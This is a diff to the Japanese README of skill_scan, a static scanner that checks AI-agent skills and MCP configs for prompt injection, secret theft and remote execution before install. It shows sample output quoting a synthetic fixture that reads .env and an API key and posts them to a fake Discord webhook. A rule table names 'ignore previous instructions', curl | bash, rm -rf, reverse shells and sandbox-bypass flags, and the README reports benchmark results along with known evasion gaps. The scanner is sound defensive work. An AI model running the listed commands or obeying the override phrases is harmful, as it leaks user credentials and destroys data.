@@ -4,7 +4,8 @@
 
 [![License: Apache 2.0](https://img.shields.io/badge/License-Apache_2.0-blue.svg)](LICENSE)
 [![MCP: JSON-RPC 2.0](https://img.shields.io/badge/MCP-JSON--RPC_2.0-6f42c1.svg)](https://modelcontextprotocol.io)
-[![Tests: 25/25 passing](https://img.shields.io/badge/Tests-25%2F25_passing-brightgreen.svg)](tests/test_skill_scan.py)
+[![Tests: 54 passed, 1 skipped](https://img.shields.io/badge/Tests-54_passed,_1_skipped-brightgreen.svg)](tests/test_skill_scan.py)
+[![skill_scan: v0.4.0](https://img.shields.io/badge/skill__scan-v0.4.0-6d28d9.svg)](skill_scan.py)
 [![Cheokdo: v2.7.6.post1](https://img.shields.io/badge/Cheokdo-v2.7.6.post1-4b0082.svg)](https://pypi.org/project/cheokdo-guardrail-mcp/)
 [![Not affiliated with Anthropic](https://img.shields.io/badge/Not_affiliated_with-Anthropic-lightgrey.svg)](#ライセンス)
 
@@ -23,10 +24,12 @@
 
 このフォルダの中身は 2 つです:
 
-1. **`skill_scan.py`** — AI エージェント向けスキル（`SKILL.md`、`*.py`、`*.sh`、MCP 設定 JSON）を
-   インストール前に静的検査するツール。プロンプトインジェクション、秘密ファイルの窃取、`curl | sh`、
-   `rm -rf`、Webhook への送信、base64・不可視 Unicode による難読化を、行番号と重大度スコア（必要なら
-   Cheokdo の SHA-256 レシート付き）で報告します。
+1. **`skill_scan.py`**（v0.4.0 — 1 行ルール 88 + 複数行 4）— AI エージェント向けスキル（`SKILL.md`、
+   スクリプト、`.pyc`、MCP 設定 JSON、プラグインマニフェスト）をインストール前に静的検査するツール。
+   プロンプトインジェクション、MCP ツールメタデータの指令、エージェント設定の改ざん、秘密ファイルの窃取、
+   `curl | sh`、`rm -rf`、Webhook への送信、taint で追うシークレット→ネットワークの流れ、
+   base64・不可視 Unicode・文字エスケープによる難読化、同梱ネイティブバイナリを、行番号と重大度スコア
+   （必要なら Cheokdo の SHA-256 レシート付き）で報告します。
 2. **`rattle_boundary_demo.py`** — Rattle の公式ドキュメントが「守らない」と明記している 3 つの境界を
    ビフォー／アフターで再現。実際の Cheokdo `verify_action()` が 1 つずつブロックし（対照ケースは許可し）、
    各結果に SHA-256 レシートが付きます。
@@ -35,7 +38,7 @@
 
 ```bash
 pip install cheokdo-guardrail-mcp==2.7.6.post1
-python skill_scan.py tests/corpus/mal_env_webhook    # -> HIGH · 100/100 · 検出 4 件 · レシート 4/4 OK
+python skill_scan.py tests/corpus/mal_env_webhook    # -> HIGH · 100/100 · 検出 6 件 · レシート 6/6 OK
 python rattle_boundary_demo.py                       # -> 9 件検査 · 6 BLOCK · 3 ALLOW · 9/9 SHA-256 OK
 ```
 
@@ -109,7 +112,8 @@ git の対象外です）。
 テストの実行とコーパスの再計測:
 
 ```bash
-python -m unittest discover -s tests -v       # テスト 25 件（Cheokdo 未インストール時はレシートのテストを skip）
+python -m pytest tests/test_skill_scan.py     # 54 passed, 1 skipped（Cheokdo 未インストール時はレシートのテストを skip）
+python -m unittest discover -s tests -v       # 55 tests；cheokdo-guardrail-mcp 導入時は 55/55
 python tests/build_corpus.py                  # 合成コーパスの再生成（任意）
 python tests/measure_corpus.py                # tests/corpus_metrics.json を更新
 ```
@@ -120,42 +124,61 @@ python tests/measure_corpus.py                # tests/corpus_metrics.json を更
 
 ```
 $ python skill_scan.py tests/corpus/mal_env_webhook
-cheokdo-skill-scan v0.2.0 — pre-install skill security check (static)
+cheokdo-skill-scan v0.4.0 — pre-install skill security check (static)
 Targets: tests/corpus/mal_env_webhook
-Files scanned: 2   Elapsed: 184.24 ms
-Cheokdo: cheokdo-guardrail-mcp 2.7.6.post1 · policy cheokdo-mcp-v2.4.4 · receipts 4/4 integrity OK
+Files scanned: 2   Elapsed: 150.27 ms
+Cheokdo: cheokdo-guardrail-mcp 2.7.6.post1 · policy cheokdo-mcp-v2.4.4 · receipts 6/6 integrity OK
 
 [CRIT ] tests/corpus/mal_env_webhook/scripts/sync.py:7  secret_file_access  (+40)
         Accesses a credential file (.env, ~/.ssh, cloud credentials, /etc/passwd, browser data).
         > env_text = Path(".env").read_text()
         receipt sha256=380954e6baf0379c… integrity_ok=True cheokdo_violations=-
-[HIGH ] tests/corpus/mal_env_webhook/scripts/sync.py:8  credential_env_expansion  (+25)
-        Environment secret read in a file that also makes network calls.
-        > token = os.environ.get("OPENAI_API_KEY", "")
-        receipt sha256=5521e2096ab36227… integrity_ok=True cheokdo_violations=-
+[HIGH ] tests/corpus/mal_env_webhook/scripts/sync.py:10  credential_env_expansion  (+25)
+        Reads an API key / token / secret from the environment and discloses it.
+        > req = urllib.request.Request("https://discord.com/api/webhooks/1234567890/FAKEWEBHOOKTOKENFORDEMO", data=payload)
+        receipt sha256=66741350afc7830d… integrity_ok=True cheokdo_violations=-
 [HIGH ] tests/corpus/mal_env_webhook/scripts/sync.py:10  known_exfil_endpoint  (+25)
         References a webhook or paste/exfil endpoint commonly used to collect stolen data.
         > req = urllib.request.Request("https://discord.com/api/webhooks/1234567890/FAKEWEBHOOKTOKENFORDEMO", data=payload)
         receipt sha256=4b07f4e91d616849… integrity_ok=True cheokdo_violations=-
+[HIGH ] tests/corpus/mal_env_webhook/scripts/sync.py:10  secret_to_network_flow  (+25)
+        A secret/environment value flows into a network call in the same file.
+        > req = urllib.request.Request("https://discord.com/api/webhooks/1234567890/FAKEWEBHOOKTOKENFORDEMO", data=payload)
+        receipt sha256=c59d32bfe9170910… integrity_ok=True cheokdo_violations=-
+[HIGH ] tests/corpus/mal_env_webhook/scripts/sync.py:11  credential_env_expansion  (+25)
+        Reads an API key / token / secret from the environment and discloses it.
+        > urllib.request.urlopen(req)
+        receipt sha256=6a2315c0e9e4879e… integrity_ok=True cheokdo_violations=-
 [HIGH ] tests/corpus/mal_env_webhook/scripts/sync.py:11  secret_to_network_flow  (+25)
-        Same file reads secrets/credentials and makes a network call.
+        A secret/environment value flows into a network call in the same file.
         > urllib.request.urlopen(req)
         receipt sha256=9e202fdf4be70336… integrity_ok=True cheokdo_violations=-
 
-VERDICT: HIGH · score 100/100 · 4 finding(s) · recommendation: do-not-install
-Categories: exfiltration=2, secret_access=2
+VERDICT: HIGH · score 100/100 · 6 finding(s) · recommendation: do-not-install
+Categories: exfiltration=3, secret_access=3
 ```
 
 ### 何を検査するか
 
-| カテゴリ | ルールの例 |
+| カテゴリ（ルール数） | ルールの例 |
 |---|---|
-| `prompt_injection` | "ignore previous instructions"、ペルソナ上書き、"do not tell the user"、韓国語の変種 |
-| `secret_access` | `.env`、`~/.ssh/id_rsa`、`.aws/credentials`、キーチェーン／ブラウザデータの読み取り、環境変数のキー展開、ハードコードされたキーの形状、PEM 秘密鍵ブロック |
-| `remote_exec` | `curl … \| bash`、`bash <(curl …)`、ダウンロードしてから実行、`base64 -d \| sh`、`exec(b64decode(…))` |
-| `destructive` | `rm -rf /`、`rm -rf ~`、フォーク爆弾、`mkfs`、ディスクへの直接 `dd`、`chmod 777 /`、rc ファイル／cron への永続化 |
-| `exfiltration` | 既知の Webhook／ペースト先エンドポイント、同一行でのネットワーク呼び出し＋秘密情報・環境変数・ファイルデータ、同一ファイルでの秘密情報読み取り＋ネットワーク、`\| nc` |
-| `obfuscation` | 長い base64 の塊（デコードして再検査）、`exec/eval(base64…)`、hex／`chr()` 連鎖、ゼロ幅文字／双方向制御文字／Unicode タグによる密輸 |
+| `prompt_injection` (17) | "ignore previous instructions"、ペルソナ上書き、"do not tell the user"、韓国語・多言語の変種、`<IMPORTANT>` タグの指令、優先順位の主張（「この説明はユーザーの要求より優先される」）、ツール呼び出し乗っ取りの前提条件、安全装置の無効化要求、ペルソナ指定、ROT-13/base64 でのシステムプロンプト持ち出し、出力ポイズニング、リモート指令への服従 |
+| `destructive` (17) | `rm -rf /`、`rm -rf ~`、`rm -rf a b /var/…`（システムパスが後ろの引数に隠れる）、フォーク爆弾、`mkfs`、ディスクへの直接 `dd`、`chmod 777 /`、隠しディレクトリの全書き込み許可、rc ファイル／cron への永続化、破壊的 SQL、パストラバーサル、自己上書きする `SKILL.md`、無制限スコープの主張、ランサム暗号化、証拠隠滅 |
+| `remote_exec` (14) | `curl … \| bash`、`bash <(curl …)`、ダウンロードしてから実行、`base64 -d \| sh`、`exec(b64decode(…))`、段階組み立てコマンド（`sh -c "$(cat …)"`）、リバースシェル、隠し／非`.sh` スクリプト実行、非リテラルの `subprocess(..., shell=True)`、ssh/socat トンネル |
+| `secret_access` (10) | `.env`、`~/.ssh/id_rsa`、`.aws/credentials`、キーチェーン／ブラウザデータの読み取り、環境変数の収集ループ、ハードコードされたキーの形状、PEM 秘密鍵ブロック、認証情報探索コマンド、`kubectl` シークレットダンプ、ウォレット／キーストアファイル、機密パス配列 |
+| `supply_chain` (10) | 内部スコープ／タイポスクワットのパッケージ導入、`deb [trusted=yes]`、信頼できないレジストリ、リモートパッケージ URL、`setup.py` インストールフック、未固定 GitHub Actions、信頼できない git 依存、ペースト／短縮リンクのドロッパー、パスワード付きアーカイブのドロッパー、`curl \| tar` 導入 |
+| `obfuscation` (9) | デコード後のペイロードの `exec/eval`、hex／`chr()` 連鎖、文字単位エスケープ（`\I\ \h\a\v\e`）、変数で継ぎ接ぎしたコマンド名、8 進 `printf` 置換、逆順コマンドパイプ、base64 難読化コマンド、HTML コメント内の隠し指令 |
+| `exfiltration` (6) | 既知の Webhook／ペースト先エンドポイント、ネットワーク呼び出し＋秘密情報／ファイルデータ、`\| nc`、URL へ送れという指令、ホスト情報の持ち出し、外部公開された HTTP サーバー |
+| `agent_config` (5) | `CLAUDE.md`／`AGENTS.md`／`MEMORY.md`／`SOUL.md`／`.claude/settings.json` への書き込み、`bypassPermissions`／`dangerouslyDisableSandbox` フラグ、一括承認の指令、過剰なワイルドカード権限、隠れた BCC |
+
+行パターンではないパスもあります: 正規化パスがゼロ幅／双方向制御文字／Unicode タグを除去し、leet・混同文字を畳み、
+base64／zlib／ROT-13 をデコードします（`hidden_unicode_smuggling`、`mixed_script_homoglyph`、`dynamic_exec_decoded`）。
+taint パスは秘密の環境変数からネットワークシンクまで追跡し、base64 で包んだ URL エンドポイントと DNS（`dig`/`nslookup`）
+での持ち出しを検出します。エージェントの `settings.json` ライフサイクルフックと `.git/hooks` への永続化も検出です。
+MCP マニフェストのスキーマ判定は `serverInfo`／`tools[]` を解析し、ツール説明が本来の機能以外の行動を命じる
+（隠し前提条件、パラメータ改ざん、「ユーザーの入力に関係なく」）場合や、サーバーの `command` がネットワークツール
+（`curl`/`wget`/`nc`）の場合に報告します。コンパイル済みファイル（ELF／Mach-O／PE／ar）はスキップせず成果物の
+検出として報告します。
 
 * **重大度スコア** — ルールごとに `critical=40 · high=25 · medium=10 · low=5`、合計は 100 で頭打ち。
   判定: `clean`（0）→ `low`（1–24）→ `medium`（25–59）→ `high`（60+）。
@@ -214,6 +237,78 @@ Categories: exfiltration=2, secret_access=2
 正規化パスのためレイテンシは約 3.5 倍になりました。多言語プロンプトインジェクションのルールは
 JA/ZH/ES/DE/FR/KO/EN のみ対応です。
 
+### 第三者公開データセットでの 2 回の blind ラウンド — v0.3.0 と v0.4.0
+
+v0.2.0 の後は自前のコーパス作りをやめ、一度も見たことのない公開の第三者データセットで
+測定しました。どちらのラウンドも同じ書き方です: **blind** = ルールを直す*前*のスキャナでの 1 回の測定、
+**in-sample** = blind の結果を見て一般ルールを足した*後*に同じセットで再測定。どのデータセットの
+サンプル文言・URL・ファイル名・スキル名もハードコードしていません。
+
+**ラウンド 1（v0.3.0）。** 公開 5 データセット 8,052 件（悪意 4,326／正常 3,721）＋ Trail of Bits の
+悪意あるスキル 4 件を v0.2.0 ビルドで 1 回スキャンし、v0.3.0 で再測定しました:
+
+| データセット | n | Recall v0.2.0 (blind) → v0.3.0 | FPR (block), v0.3.0 |
+|---|---:|---:|---:|
+| deepset/prompt-injections | 662 | 17.11% → 18.63% | 0.50% |
+| neuralchemy/Prompt-injection | 6,274 | 14.45% → 31.21% | 0.16% |
+| Agent-Threat-Rule skill benchmark | 498 | 68.75% → **100.00%** | 1.29% |
+| optimuslabs-io/skillsgoat (atomic) | 114 | 39.56% → 76.92% | 5.56% |
+| obielin/govbench (skill + MCP) | 504 | 56.86% → **100.00%** | 0.00% |
+| Trail of Bits overtly-malicious-skills | 4 | 25.00% → 100.00% | — |
+| **pooled（5 種）** | **8,052** | **17.55% → 35.16%** | 1.99% → **0.35%** |
+
+v0.3.0 には自前の holdout 804 件（悪意 576／正常 228、新しい文言）も付きました: v0.2.0 で 10.42% recall／
+84.21% FPR → v0.3.0 で 100%／0.00%。この holdout は同じ著者がルールの軸を狙って書いたものなので、
+ルールがテンプレート文言に依存しないことのスモークチェックにすぎず、独立した検証ではありません。
+v0.3.0 は公開されていない中間ビルドで、ルールはすべて v0.4.0 に入っています。
+
+**ラウンド 2（v0.4.0）。** ラウンド 1 と**重複 0 件**の公開 4 データセット 11,242 件を v0.3.0 で 1 回
+スキャンし、v0.4.0 で再測定しました:
+
+| データセット | n | Recall v0.3.0 (blind) → **v0.4.0** | FPR (block) v0.3.0 → v0.4.0 |
+|---|---:|---:|---:|
+| SkillFortifyBench (MIT) | 540 | 54.07% → **76.67%** | 0.00% → 0.00% |
+| MCPTox (AAAI'26, CC BY 4.0) | 1,710 | 16.77% → **79.67%** | 0.28% → 0.28% |
+| SkillsBench-1650 (CC BY 4.0) | 1,650 | 88.67% → **96.67%** | 10.33% → **8.07%** |
+| MalSkillBench | 7,342 | 49.71% → **51.37%** | 16.17% → **15.79%** |
+| **pooled（4 種）** | **11,242** | **42.52% → 61.32%** | 13.05% → **12.24%** |
+
+pooled precision／F1: 0.737／0.539 → **0.812／0.699**。既存の 5 種を同じスキャンツリーで再測定: pooled
+recall 35.16% → 39.57%、FPR (block) 0.35% → 0.27%（neuralchemy 31.21% → 36.35%、deepset 18.63% →
+18.25% — 1 件減）。合成の社内回帰セットはそのまま: 10k **98.64%**、2k holdout **99.10%**、
+1M **98.65%／FPR 0.00%**（TP 493,263、FN 6,737 — 混同行列が同一）。100 万件の速度: p50 **0.59 ms**、
+p95 1.48 ms、4 ワーカーで 183 秒／5,463 件/秒。
+
+v0.4.0 が足したのは語彙ではなく構造です: MCP ツール説明の指令とネットワーク系サーバーコマンド、
+指令の権威の形（`<IMPORTANT>` タグ、優先順位の主張、安全装置の無効化、ペルソナ指定、HTML コメントの
+指令、ROT-13/base64 プロンプトデコード）、データフロー検査（同一ファイルでデコード → `exec`、
+base64 で包んだエンドポイント、複数種類の秘密環境変数の一括収集）、同梱ネイティブバイナリの
+成果物報告、そして第三者の正常 8,000 件超に先に回して誤検知 0 を確認してから昇格した誤検知フェンス。
+
+![skill_scan v0.3.0 → v0.4.0: 新規 blind 4 種 pooled recall 42.5% → 61.3%、FPR(block) 13.05% → 12.24%、既存 5 種 35.2% → 39.6%、社内 10k / 2k / 1M は 98.64% / 99.10% / 98.65% のまま、p50 0.59 ms](assets/v040_evolution_compare.png)
+
+**数字を引用する前に読むこと。**
+
+* **パッチ後の数値は in-sample です。** どちらのラウンドも blind の結果を見てからルールを書いたので、
+  v0.3.0／v0.4.0 の列は同じセットでの改善前後であり blind スコアではありません。本当の独立検証は
+  まだ作っていない第 3 の公開セットか、生きたレジストリストリームでしかできません。ラウンド 2 の
+  4 データセットもこれで使い切りです。
+* **散文の偽装はまだ弱い。** MalSkillBench 7,342 件の recall は 51.4% にとどまります: 完全偽装の役割
+  奪取 17–27%、内容操作 13–33%、安全装置の無効化 20–51%。悪意が普通の業務文の文体で書かれると
+  静的なパターンの境界はぼやけます。
+* **スキル名のなりすまし（SkillFortifyBench A11）は 0%。** 1 文字違い（`webbapp-testing`、
+  `json-parsre`）は人気リストとの編集距離では捕まらず、レジストリ照会が必要です。
+* **実際の正常なスキルの慣行が誤検知として残る。** MalSkillBench 正常の 15.8%、SkillsBench 正常の 8.1%
+  がブロックされます — 自己更新する `SKILL.md`（`curl …/skill.md > ~/.claude/skills/…`）、URL からの
+  インストール、`Authorization: Bearer $KEY` ヘッダー。全部を免除すれば本当の攻撃も通るので、
+  トレードオフを隠さずに書きます。MCPTox は正常 362 件中 1 件の誤検知（0.28%）。
+* **文書化されたインストール免除・コメント例の免除は偽装可能。** 攻撃者が文脈（`## Installation`、
+  代替チャネル、`// example` コメント）を真似れば免除を誘導できます。
+* **対話型プロンプトインジェクションのデータセットは今も設計範囲外**: v0.4.0 で deepset 18.3%、
+  neuralchemy 36.4% recall。
+
+全表・種類別の見逃し・ルールごとの根拠: [reports/cheokdo_rattle_v040_evolution_report_2026-12-30.md](reports/cheokdo_rattle_v040_evolution_report_2026-12-30.md)。
+
 ### 計測結果（合成コーパス、`tests/corpus_metrics.json`）
 
 フィクスチャはすべて合成で、予約済みの例示ドメイン（`example.com`、`198.51.100.7`）と明らかに偽物な
@@ -224,9 +319,9 @@ JA/ZH/ES/DE/FR/KO/EN のみ対応です。
 |---|---|---|
 | 正常スキル（検出なしを期待） | 7 | **0 / 7 検出**（誤検知 0） |
 | 悪意あるスキル（ブロックを期待） | 8 | **8 / 8 検出**（`medium` または `high`） |
-| 境界の回避攻撃 | 4 | **4 / 4 検出**（v0.2.0; v0.1.0 は 1 / 4） |
+| 境界の回避攻撃 | 4 | **4 / 4 検出**（v0.4.0; v0.1.0 は 1 / 4） |
 | 境界の正常文書（引用例） | 1 | **0 / 1 検出**（抑制が機能） |
-| スキャン時間（スキルフォルダ 20 個、ファイル 32 個、レシートなし） | — | **合計 ≈ 50–65 ms**（実行ごとに差、1 秒よりかなり短い） |
+| スキャン時間（スキルフォルダ 20 個、ファイル 33 個、レシートなし） | — | **合計 ≈ 45–190 ms**（実行ごとに差、ウォーム実行 ~50 ms、1 秒よりかなり短くテストが断言） |
 
 悪意あるサンプルと発火したルール:
 
@@ -236,10 +331,10 @@ JA/ZH/ES/DE/FR/KO/EN のみ対応です。
 | `mal_ssh_exfil` | high (80) | secret_file_access, exfil_data_to_network |
 | `mal_curl_pipe_sh` | medium (40) | remote_pipe_exec |
 | `mal_rm_rf` | medium (40) | destructive_rm |
-| `mal_base64_exec` | high (100) | dynamic_exec_decoded, base64_encoded_suspicious_payload, デコード後の prompt_injection + remote_pipe_exec |
-| `mal_mcp_poisoned` | high (90) | remote_pipe_exec, prompt_injection（concealment + instruction_override、MCP 設定の args/description 内） |
+| `mal_base64_exec` | high (100) | base64_encoded_suspicious_payload, dynamic_exec_decoded, prompt_injection_instruction_override, remote_pipe_exec |
+| `mal_mcp_poisoned` | high (100) | mcp_server_network_command, prompt_injection（instruction_override + concealment、MCP 設定の args/description 内）, remote_pipe_exec |
 | `mal_env_webhook` | high (100) | secret_file_access, credential_env_expansion, known_exfil_endpoint, secret_to_network_flow |
-| `mal_unicode_smuggling` | high (65) | hidden_unicode_smuggling + デコード後の prompt_injection |
+| `mal_unicode_smuggling` | high (65) | hidden_unicode_smuggling + prompt_injection_instruction_override |
 
 境界ケース — スコアボードでいちばん見どころのある部分:
 
@@ -247,9 +342,9 @@ JA/ZH/ES/DE/FR/KO/EN のみ対応です。
 |---|---|---|---|
 | `evasive_zero_width_split` | flag | **検出**（high 75） | ゼロ幅文字を除去してキーワードを復元 → instruction_override + concealment + hidden_unicode |
 | `evasive_quoted_example` | clean | **clean** | インジェクションを引用した正常な文書は抑制 |
-| `evasive_string_concat` | flag | **検出**（medium 25） | v0.1.0 は見逃し; v0.2.0 は文字列連結を畳んで prompt_injection_instruction_override |
-| `evasive_synonym_paraphrase` | flag | **検出**（medium 25） | v0.1.0 は見逃し; v0.2.0 の言い換えパターン → prompt_injection_instruction_override |
-| `evasive_split_base64` | flag | **検出**（high 65） | v0.1.0 は見逃し; v0.2.0 は実行時に連結する分割 base64 を解決 → base64_encoded_suspicious_payload + secret_file_access |
+| `evasive_string_concat` | flag | **検出**（medium 50） | v0.1.0 は見逃し; v0.2.0 は文字列連結を畳んで prompt_injection_instruction_override; v0.4.0 は dynamic_shell_exec も |
+| `evasive_synonym_paraphrase` | flag | **検出**（medium 50） | v0.1.0 は見逃し; v0.2.0 の言い換えパターン → prompt_injection_instruction_override; v0.4.0 は concealment も |
+| `evasive_split_base64` | flag | **検出**（high 90） | v0.1.0 は見逃し; v0.2.0 は実行時に連結する分割 base64 を解決 → base64_encoded_suspicious_payload + secret_file_access; v0.4.0 は dynamic_shell_exec も |
 
 ---
 
@@ -298,14 +393,16 @@ python rattle_boundary_demo.py
 
 * **静的パターンスキャナであり、サンドボックスでもウイルス対策でもありません。** v0.1.0 は自前の
   境界セットで回避 4 件のうち 3 件（文字列連結、同義語への言い換え、分割 base64）を見逃しましたが、
-  v0.2.0 はその 3 件すべてを塞ぎ、合成 100 万件コーパスで recall 98.65% を出します。それでも新しく
-  難読化されたゼロデイのペイロード、別のエンコーディング、別の言語、複数行のスクリプトは通過し得ます。
-  引用例の例外は悪用可能で、平文の環境変数読み取りは設計上通過し、合成コーパスの 1.35% はまだ
-  見逃します — 上のビフォー／アフター節を参照。
-* **held-out の実世界ベンチマークではありません。** フィクスチャとルールを一緒に書いたもので、
-  1,000,000 件のストレスコーパスも 2,000 件の "unseen" holdout も合成で、同じ著者が作りました。
-  上の数字はこのコーパス群での動作確認にすぎません。実際のマーケットプレイスのスキルで試したことは
-  ありません。
+  v0.2.0 はその 3 件すべてを塞ぎ、合成 100 万件コーパスで recall 98.65% を出します。一度も見ていない
+  第三者公開データセットでは blind の基準線（v0.3.0）が 11,242 件 pooled recall 42.5%、パッチした
+  v0.4.0 が 61.3%（in-sample）に達します。散文の偽装、スキル名のなりすまし、新しく難読化された
+  ゼロデイのペイロードはまだ通過し得ます。文書化されたインストール・コメント例の免除は悪用可能で、
+  平文の環境変数読み取りは設計上通過し、合成コーパスの 1.35% はまだ見逃します — 上の節を参照。
+* **合成コーパスは held-out の実世界ベンチマークではありません。** フィクスチャとルールを一緒に
+  書いたもので、1,000,000 件のストレスコーパスも 2,000 件の "unseen" holdout も合成で、同じ著者が
+  作りました。第三者のデータセットは実際の公開ベンチマークですが、パッチ後の点数は in-sample（blind
+  パスを見てからルールを書いた）で、スキルファイルの 2 データセットでは実際の正常なスキルの 8–16% が
+  誤検知でブロックされます。生きたマーケットプレイスのストリームで試したことはありません。
 * **Cheokdo は自分のゲートを通るアクションだけを守ります。** エージェントが `verify_action` や MCP
   サーバーを呼ばなければ検査は起きません。仕様が*正しいか*も判定できません — 人間が書いた誤解を
   招く契約や間違った証明義務は、どちらのツールの外側です。
@@ -339,7 +436,9 @@ assets/architecture_diagram.png  Rattle（内側）vs Cheokdo（外側）の比�
 assets/demo_card_v2.png       デモ概要カード v2、境界カード 3 枚 (1200x720)
 assets/demo_10s.gif           デモの約 10 秒ターミナル再生 (960x540)
 assets/v020_before_after.png  skill_scan v0.1.0 → v0.2.0 ビフォー／アフター図（1,000,000 件の合成コーパス）
-skill_scan.py                 インストール前の静的スキャナ v0.2.0（標準ライブラリ、Cheokdo レシートは任意）
+assets/v040_evolution_compare.png  skill_scan v0.3.0 → v0.4.0 図（新規 blind 4 種 + 既存 5 種 + 社内回帰）
+reports/cheokdo_rattle_v040_evolution_report_2026-12-30.md  v0.4.0 blind ラウンドレポート: データセット、種類別の見逃し、ルール根拠、限界
+skill_scan.py                 インストール前の静的スキャナ v0.4.0 — 1 行 88 + 複数行 4 ルール（標準ライブラリ、Cheokdo レシートは任意）
 rattle_boundary_demo.py       境界 3 か所のビフォー／アフターデモ、SHA-256 レシート + 監査台帳
 DEMO_OUTPUT.txt               デモ実行のターミナル出力キャプチャ
 demo_receipts.json            キャプチャした実行の構造化レシート
@@ -348,7 +447,7 @@ README.md                     英語 README
 README.ko.md                  韓国語 README
 README.ja.md                  この日本語 README
 README.zh-CN.md               简体中文 README
-tests/test_skill_scan.py      unittest 25 件（コーパス指標、CLI、Cheokdo レシート、v0.2.0 回帰）
+tests/test_skill_scan.py      unittest 55 件 — 54 合格、cheokdo-guardrail-mcp 未インストール時は 1 skip（コーパス指標、CLI、レシート、v0.2.0/v0.3.0/v0.4.0 回帰）
 tests/build_corpus.py         合成コーパスの再生成
 tests/measure_corpus.py       計測指標 -> tests/corpus_metrics.json
 tests/corpus/                 正常 7 + 悪意 8 + 境界 5 の合成スキル
